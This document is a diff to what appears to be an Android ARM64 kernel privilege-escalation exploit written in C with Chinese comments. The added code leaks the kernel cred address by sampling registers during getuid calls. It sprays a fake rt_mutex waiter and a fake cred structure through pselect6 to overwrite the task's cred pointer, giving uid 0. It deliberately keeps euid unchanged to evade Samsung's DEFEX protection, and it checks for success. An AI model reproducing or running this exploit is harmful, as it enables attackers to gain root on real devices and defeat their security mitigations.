@@ -562,6 +562,42 @@ static int collect_cs(struct prec *out, int max, long it)
     return n;
 }
 
+static int collect(struct prec *out, int max, int mode);   /* fwd for leak_cred_x8 */
+static uint64_t leak_cred_x8(void)   /* ★A406: 从 getuid 路径的 x8 采样里捞 real cred 地址 */
+{
+    enum { N = 120000 };
+    struct prec *rs = calloc(N, sizeof(*rs));
+    uint64_t vals[64]; int cnt[64]; int nv = 0, i, k, n, best = 0;
+    uint64_t bv = 0;
+    if (!rs) return 0;
+    n = collect(rs, N, 7);
+    for (i = 0; i < n; i++) {
+        uint64_t v = rs[i].x8;
+        if ((v >> 40) != 0xffffffULL) continue;
+        if ((v >> 32) == 0xffffff80ULL) continue;
+        if (v & 0x3f) continue;              /* ★A408: cred 是 kmalloc 对象，64 对齐 */
+        if ((v & 0xfff) == 0) continue;      /* ★A408: 排除页对齐（perf buffer / slab page / vmemmap） */
+        if (v < 0xffffffc000000000ULL || v > 0xffffffc300000000ULL) continue;   /* physmap 区间 */
+        for (k = 0; k < nv; k++) if (vals[k] == v) break;
+        if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
+        if (++cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
+    }
+    { int f = open("/sdcard/gl_x8.txt", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+      if (f >= 0) { char b[256]; int l = snprintf(b, sizeof b, "n=%d nv=%d best=%#llx votes=%d\n", n, nv,
+                                                   (unsigned long long)bv, best);
+          int q; for (q = 0; q < 3 && q < nv; q++) {
+              int bi = -1, j; for (j = 0; j < nv; j++) if (cnt[j] > 0) { bi = j; break; }
+              if (bi < 0) break;
+              l += snprintf(b + l, sizeof b - l, "  cand%#llx x%d\n", (unsigned long long)vals[bi], cnt[bi]);
+              cnt[bi] = 0; }
+          write(f, b, (size_t)l); fsync(f); close(f); } }
+    free(rs);
+    printf("[x8] n=%d nv=%d cred=%#llx votes=%d\n", n, nv, (unsigned long long)bv, best);
+    fflush(stdout);
+    if (bv) g_my_cred = bv;
+    return bv;
+}
+
 static int collect(struct prec *out, int max, int mode);   /* 前置声明 */
 
 /* ★2447: 从 __arm64_sys_getuid 泄漏 cred
@@ -635,6 +671,8 @@ static int collect(struct prec *out, int max, int mode)
 
     if (mode == 0) {
         for (long i = 0; i < 400000L; i++) syscall(SYS_getppid);
+    } else if (mode == 7) {          /* ★A406: 循环 getuid ⇒ 采样 x8 = cred */
+        for (long i = 0; i < 200000L; i++) syscall(SYS_getuid);
     } else if (mode == 5) {
         /* ★2452: 10000 次 × period1 ⇒ 全部样本落在缓冲内（4MB≈14500 样本） */
         for (long i = 0; i < 10000L; i++)
@@ -1683,6 +1721,46 @@ static void stamp_waiter(void)
         free(fs);
         return;
     }
+    if (getenv("G12_STAMP_FX4")) {   /* ★A404: 换 cred 指针，fake cred 只改 uid=0（euid/egid/fsuid=2000 躲 DEFEX） */
+        long nfds = 320;
+        size_t szf = (size_t)(((nfds + 63) / 64) * 8);      /* 40 */
+        unsigned char *fsx = (unsigned char *)calloc(1, szf * 3);
+        long boff4 = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
+        uint64_t bits4 = (uint64_t)g_stack_base + (uint64_t)boff4;
+        uint64_t cred4 = bits4 + (getenv("G12_FX4_CRED_OFF") ? (uint64_t)strtoull(getenv("G12_FX4_CRED_OFF"), NULL, 0) : 0x58);
+        uint64_t lk4   = bits4 + (getenv("G12_FX4_LK_OFF")   ? (uint64_t)strtoull(getenv("G12_FX4_LK_OFF"), NULL, 0) : 0xc0);
+        uint64_t target4 = (uint64_t)g_task + (getenv("G12_FX4_TASKREL") ? (uint64_t)strtoull(getenv("G12_FX4_TASKREL"), NULL, 0) : 0x7f8);
+        if (!fsx || !g_task) { free(fsx); return; }
+        { struct rlimit rl; rl.rlim_cur = rl.rlim_max = (rlim_t)(nfds + 1024); setrlimit(RLIMIT_NOFILE, &rl); }
+        /* waiter->tree：parent=(target-8)|RED、rb_right=cred4、rb_left=0 */
+        *(uint64_t *)(fsx + 0x08) = (target4 - 8ULL) | (getenv("G12_FX4_BLACK") ? 1ULL : 0ULL);
+        *(uint64_t *)(fsx + 0x10) = cred4;
+        *(uint64_t *)(fsx + 0x18) = 0;
+        *(uint64_t *)(fsx + 0x20) = 0; *(uint64_t *)(fsx + 0x28) = 0; *(uint64_t *)(fsx + 0x30) = 0;
+        *(uint64_t *)(fsx + 0x38) = (uint64_t)g_task;   /* waiter->task */
+        *(uint64_t *)(fsx + 0x40) = lk4;                /* waiter->lock = 假锁（res_ex 全零区） */
+        *(uint32_t *)(fsx + 0x48) = 110;                /* waiter->prio */
+        *(uint64_t *)(fsx + 0x50) = 0;                  /* deadline */
+        /* ---- fake cred：usage/uid/gid/suid/sgid/euid/egid/fsuid ---- */
+        *(uint32_t *)(fsx + 0x58) = 1;                  /* usage */
+        *(uint32_t *)(fsx + 0x5c) = 0;                  /* uid = 0  ← 判据 B */
+        *(uint32_t *)(fsx + 0x60) = 2000;               /* gid */
+        *(uint32_t *)(fsx + 0x64) = 0;                  /* suid */
+        *(uint32_t *)(fsx + 0x68) = 2000;               /* sgid */
+        *(uint32_t *)(fsx + 0x6c) = 2000;               /* euid  ← 与 stored 一致，不违 DEFEX */
+        *(uint32_t *)(fsx + 0x70) = 2000;               /* egid */
+        *(uint32_t *)(fsx + 0x74) = 2000;               /* fsuid */
+        errno = 0;
+        { int _rep4 = getenv("G12_SPRAY_REP") ? atoi(getenv("G12_SPRAY_REP")) : 3; int _k4;
+          for (_k4 = 0; _k4 < _rep4; _k4++) {
+              struct timeval tv4; tv4.tv_sec = 0; tv4.tv_usec = 0;
+              long r4 = syscall(SYS_pselect6, (int)nfds, fsx, fsx + szf, fsx + 2 * szf, &tv4, (void *)0);
+              g_stamp_ret = (r4 < 0) ? -errno : (int)r4; g_stamp_errno = errno;
+          } }
+        g_fx2_bits = bits4; g_fx2_cred = cred4; g_fx_bits = bits4;
+        free(fsx);
+        return;
+    }
     if (getenv("G12_STAMP_FX1")) {   /* ★A283: pselect(320) 全 waiter 喷涂（bits = waiter-0x08，KP1663 实测）
                                       * node 红节点 + parent=target-8 ⇒ rb_erase 干净写 target（无再平衡） */
         long nfds = getenv("G12_FX1_NFDS") ? atol(getenv("G12_FX1_NFDS")) : 320;  /* ★A399: 可配 */
@@ -1698,7 +1776,9 @@ static void stamp_waiter(void)
                                                : bits + 0xc0;
         uint64_t target = 0;
         int k;
-        if (getenv("G12_FX1_TARGET_REL"))
+        if (getenv("G12_FX1_CREDREL"))   /* ★A407: 直接打 real cred（活指针派生，无需符号） */
+            target = g_my_cred + (uint64_t)strtoull(getenv("G12_FX1_CREDREL"), NULL, 0);
+        else if (getenv("G12_FX1_TARGET_REL"))
             target = g_text + (uint64_t)strtoull(getenv("G12_FX1_TARGET_REL"), NULL, 0);
         else if (getenv("G12_FX1_TARGET"))
             target = (uint64_t)strtoull(getenv("G12_FX1_TARGET"), NULL, 0);
@@ -2645,7 +2725,7 @@ static void *w_thr(void *a)
                     }
                   } }
             }
-            if (!getenv("G12_STAMP_FX1")) {   /* ★A402: FX1 需要先喷涂再 park */
+            if (!getenv("G12_STAMP_FX1") && !getenv("G12_STAMP_FX4")) {   /* ★A405: FX1/FX4 都要先喷涂再 park */
                 g_w_stamped = 1; __sync_synchronize();
                 for (;;) __asm__ __volatile__("yield" ::: "memory"); } }
         for (;;) pause();
@@ -2658,7 +2738,7 @@ static void *w_thr(void *a)
     /* no syscall between the requeue and the deliberate stack write */
     waitv(&g_stamp_go);
     stamp_waiter();
-    if (getenv("G12_STAMP_FX1")) {   /* ★A402: 喷涂完成 → 置位给 main → 纯用户态自旋（此后零 syscall） */
+    if (getenv("G12_STAMP_FX1") || getenv("G12_STAMP_FX4")) {   /* ★A405: FX1/FX4 喷涂后纯自旋 */
         g_w_stamped = 1; __sync_synchronize();
         for (;;) __asm__ __volatile__("yield" ::: "memory"); }
     /* A259: **stamp 之后绝不能有任何 syscall**（mark=open/write/fsync 会覆盖刚涂的栈区）
@@ -3177,6 +3257,11 @@ static int run_stage(uint64_t pc, uint64_t right)
             for (;;) __asm__ __volatile__("yield" ::: "memory");
         }
         { char _b[64]; snprintf(_b, sizeof _b, "trig-loop n=%d done", _m); mark(_b); }
+        if (getenv("G12_FX4_VERIFY")) {   /* ★A404: cred 应已换成 fake（uid=0, euid=2000）⇒ 直接 getuid */
+            int u4 = (int)syscall(SYS_getuid);
+            { char _b4[80]; snprintf(_b4, sizeof _b4, "fx4 getuid=%d (0=SUCCESS)", u4); mark(_b4); }
+            for (;;) __asm__ __volatile__("yield" ::: "memory");
+        }
         { int _f3 = open("/proc/self/comm", O_RDONLY);   /* ★A323: main 自己的 comm（g_task 通常就是 main） */
           if (_f3 >= 0) { char _c3[64]; int _n3 = (int)read(_f3, _c3, sizeof _c3 - 1);
               if (_n3 > 0) { _c3[_n3] = 0; { char _b[96]; snprintf(_b, sizeof _b, "comm_self='%s'", _c3); mark(_b); } }
@@ -3362,6 +3447,7 @@ int main(int argc, char **argv)
     if (g_sock < 0) { perror("socket"); return 1; }
 
     mark("leak-start");
+    if (getenv("G12_LEAK_X8")) { (void)leak_cred_x8(); mark(g_my_cred ? "x8-cred-ok" : "x8-cred-fail"); }
     if (getenv("G12_SKIP_SLIDE")) {   /* ★A378: guest 里没有 PMU ⇒ 跳过 perf 泄漏 */
         g_text = getenv("G12_TEXT_BASE") ? (uint64_t)strtoull(getenv("G12_TEXT_BASE"), NULL, 0) : KIMAGE_TEXT_BASE;
         mark("skip-slide");
